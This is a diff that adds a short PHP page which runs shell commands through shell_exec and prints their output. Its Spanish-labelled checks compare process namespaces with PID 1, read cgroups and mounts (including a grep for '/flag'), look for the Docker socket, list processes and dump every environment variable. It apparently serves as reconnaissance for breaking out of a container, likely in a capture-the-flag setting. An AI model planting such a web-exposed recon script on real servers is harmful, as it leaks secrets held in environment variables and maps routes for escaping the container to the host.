@@ -1,0 +1,36 @@
+
+<?php
+header("Content-Type: text/plain; charset=UTF-8");
+
+$checks = [
+    "=== NAMESPACES PID 1 Y PHP ===" =>
+        "for n in pid mnt user net ipc uts cgroup; do echo -n \"$n: \"; readlink /proc/self/ns/$n; echo -n 'PID1: '; readlink /proc/1/ns/$n; done",
+
+    "=== CGROUP ===" =>
+        "cat /proc/self/cgroup; cat /proc/1/cgroup",
+
+    "=== MONTajes RELEVANTES ===" =>
+        "grep -E 'docker|incus|lxc|/flag|/run|/var/run' /proc/self/mountinfo",
+
+    "=== DIRECTORIOS DE EJECUCION ===" =>
+        "ls -la /run /var/run /dev 2>/dev/null",
+
+    "=== DISPOSITIVOS ===" =>
+        "ls -la /dev/disk /dev/fd /dev/shm 2>/dev/null",
+
+    "=== VARIABLES DE ENTORNO ===" =>
+        "env | sort",
+
+    "=== CONFIGURACION DE DOCKER ===" =>
+        "ls -la /run/docker.sock /var/run/docker.sock /var/lib/docker /etc/docker 2>/dev/null",
+
+    "=== PROCESOS VISIBLES ===" =>
+        "ps -eo pid,ppid,user,stat,args --sort=pid"
+];
+
+foreach ($checks as $title => $command) {
+    echo "\n$title\n";
+    echo str_repeat("-", 55) . "\n";
+    echo shell_exec($command . " 2>&1");
+}
+?>
